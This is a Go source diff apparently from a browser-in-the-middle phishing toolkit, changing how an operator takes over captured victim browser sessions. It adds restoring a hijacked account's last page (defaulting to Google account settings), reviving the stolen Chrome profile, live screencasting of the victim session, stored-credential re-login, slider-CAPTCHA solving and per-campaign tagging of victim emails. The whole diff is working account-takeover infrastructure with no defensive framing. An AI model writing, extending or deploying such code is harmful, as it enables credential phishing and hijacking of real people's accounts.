@@ -420,7 +420,7 @@ func (m *BitmManager) serveTakeover(w http.ResponseWriter, r *http.Request, pl *
 	if bs != nil && (bs.pl == nil || pl == nil || bs.pl.Name != pl.Name) {
 		bs = nil
 	}
-	log.Debug("bitm takeover: token=%s active=%v", tok, bs != nil)
+	log.Debug("bitm takeover: token=%s active=%v", bitmTokenTag(tok), bs != nil)
 	if bs == nil {
 		bs = m.restoreTakeover(tok, pl)
 	}
@@ -433,19 +433,29 @@ func (m *BitmManager) serveTakeover(w http.ResponseWriter, r *http.Request, pl *
 		bs.frozen = false
 		bs.snapMu.Unlock()
 		go bs.snapLoop()
-		go bs.pushSnapshot()
 	}
 	bs.restored = true
-	go func() {
-		bs.navigateTo("https://myaccount.google.com/")
-		bs.restoreLogin()
-	}()
+	// Only navigate a restored browser that has no live page yet. Reconnecting
+	// to an active takeover (or restoring a saved snapshot URL) must not throw
+	// away the operator's current page/draft.
+	bs.snapMu.Lock()
+	curURL := bs.lastURL
+	bs.snapMu.Unlock()
+	if curURL == "" || curURL == "about:blank" {
+		target := "https://myaccount.google.com/"
+		if pl != nil && pl.Name != "google" {
+			target = bs.startURL()
+		}
+		go bs.navigateTo(target)
+	}
+	go bs.pushSnapshot()
 	bs.mu.Lock()
 	bs.lastSeen = time.Now()
 	bs.mu.Unlock()
 	w.Header().Set("Content-Type", "text/html; charset=utf-8")
 	w.Header().Set("Cache-Control", "no-store")
 	w.Header().Set("X-Robots-Tag", "noindex, nofollow")
+	w.Header().Set("Referrer-Policy", "no-referrer")
 	_, _ = w.Write([]byte(bitmShellHTML))
 }
 
@@ -488,6 +498,14 @@ func (m *BitmManager) restoreTakeover(tok string, pl *Phishlet) *BitmSession {
 				bs.snapMu.Lock()
 				bs.snap, bs.frames, bs.lastURL, bs.seq = pv.HTML, pv.Frames, pv.URL, 1
 				bs.snapMu.Unlock()
+				if strings.HasPrefix(pv.URL, "https://") || strings.HasPrefix(pv.URL, "http://") {
+					bs.restoreURL = pv.URL
+				}
+			}
+		}
+		if raw, err := os.ReadFile(filepath.Join(bs.userDataDir, "bitm-last-url.txt")); err == nil {
+			if u := strings.TrimSpace(string(raw)); strings.HasPrefix(u, "https://") || strings.HasPrefix(u, "http://") {
+				bs.restoreURL = u
 			}
 		}
 		if raw := ds.Custom["bitm_env"]; raw != "" {
@@ -505,7 +523,7 @@ func (m *BitmManager) restoreTakeover(tok string, pl *Phishlet) *BitmSession {
 		m.mu.Lock()
 		m.sessions[bs.token] = bs
 		m.mu.Unlock()
-		log.Debug("bitm takeover: restored %s", bs.token)
+		log.Debug("bitm takeover: restored %s", bitmTokenTag(bs.token))
 		bs.start()
 		return bs
 	}
@@ -730,6 +748,16 @@ func (m *BitmManager) newEngineSession(pl *Phishlet, r *http.Request) (string, f
 	if err := m.p.db.CreateSession(s.Id, pl.Name, landing, r.Header.Get("User-Agent"), remoteAddr); err != nil {
 		log.Error("database: %v", err)
 	}
+	if r != nil {
+		if slug, email, _ := m.p.campaignFromRequest(r); slug != "" {
+			s.SetCustom("campaign", slug)
+			_ = m.p.db.SetSessionCustom(s.Id, "campaign", slug)
+			if email != "" {
+				s.SetCustom("lead_email", email)
+				_ = m.p.db.SetSessionCustom(s.Id, "lead_email", email)
+			}
+		}
+	}
 	s.RemoteAddr = remoteAddr
 	s.UserAgent = r.Header.Get("User-Agent")
 	s.PhishLure = lure
@@ -811,6 +839,7 @@ type BitmSession struct {
 	restored    bool
 	restoreUser string
 	restorePass string
+	restoreURL  string
 
 	frameMu    sync.Mutex
 	frame      string
@@ -831,6 +860,7 @@ type BitmSession struct {
 	seq       int64
 	snapBusy  bool
 	castOn    bool
+	castSess  string
 	frozen    bool
 	autoFired map[string]bool
 
@@ -1595,6 +1625,13 @@ func (b *BitmSession) maybeSolveSlider() {
 	})
 	log.Debug("bitm: slider drag %.0f->%.0f frame=%v", ax, ax+travel, hit.Frame != nil)
 	go b.burst()
+}
+
+func bitmTokenTag(tok string) string {
+	if len(tok) <= 8 {
+		return "***"
+	}
+	return tok[:8] + "…"
 }
 
 func bitmButton(n int) string {
@@ -2910,7 +2947,7 @@ func (b *BitmSession) pushSnapshot() {
 		b.snapMu.Unlock()
 	}()
 
-	castMode := b.pl != nil && b.pl.bitmCast
+	castMode := b.takeover || (b.pl != nil && b.pl.bitmCast)
 	if castMode {
 		b.startCast()
 	}
@@ -2948,6 +2985,9 @@ func (b *BitmSession) pushSnapshot() {
 		b.snapMu.Lock()
 		b.lastURL, b.lastText = metaOut.U, metaOut.X
 		b.snapMu.Unlock()
+		if b.takeover && b.userDataDir != "" && strings.HasPrefix(metaOut.U, "https://") {
+			_ = os.WriteFile(filepath.Join(b.userDataDir, "bitm-last-url.txt"), []byte(metaOut.U), 0o600)
+		}
 		return
 	}
 	go b.maybeSolveSlider()
@@ -3028,9 +3068,18 @@ func (b *BitmSession) screencastParams() map[string]any {
 }
 
 func (b *BitmSession) startCast() {
+	sid := b.session()
+	if sid == "" || b.frameConn() == nil {
+		// The browser/page target is not attached yet. Do not flip castOn here:
+		// callers such as the restored-takeover path invoke pushSnapshot before
+		// start() finishes dialing, and marking the cast active early would make
+		// every later attempt a no-op, leaving the viewer on a black canvas.
+		return
+	}
 	b.snapMu.Lock()
-	already := b.castOn
+	already := b.castOn && b.castSess == sid
 	b.castOn = true
+	b.castSess = sid
 	b.snapMu.Unlock()
 	if already {
 		return
@@ -3047,6 +3096,7 @@ func (b *BitmSession) stopCast() {
 		return
 	}
 	b.castOn = false
+	b.castSess = ""
 	b.snapMu.Unlock()
 	b.call("Page.stopScreencast", nil)
 	b.broadcast(map[string]any{"t": "mirror"})
@@ -3227,6 +3277,9 @@ func (b *BitmSession) restoreLogin() {
 }
 
 func (b *BitmSession) startURL() string {
+	if b.restored && b.restoreURL != "" {
+		return b.restoreURL
+	}
 	if b.restored && b.pl != nil && b.pl.Name == "google" {
 		return "https://myaccount.google.com/"
 	}
@@ -3250,6 +3303,13 @@ func (b *BitmSession) launch() error {
 	}
 	if err := os.MkdirAll(b.userDataDir, 0o700); err != nil {
 		return err
+	}
+	if b.takeover {
+		// A killed/crashed previous Chrome leaves singleton symlinks pointing at
+		// the old host/PID; Chrome then refuses to start in the restored profile.
+		for _, n := range []string{"SingletonLock", "SingletonCookie", "SingletonSocket"} {
+			_ = os.RemoveAll(filepath.Join(b.userDataDir, n))
+		}
 	}
 
 	args := []string{
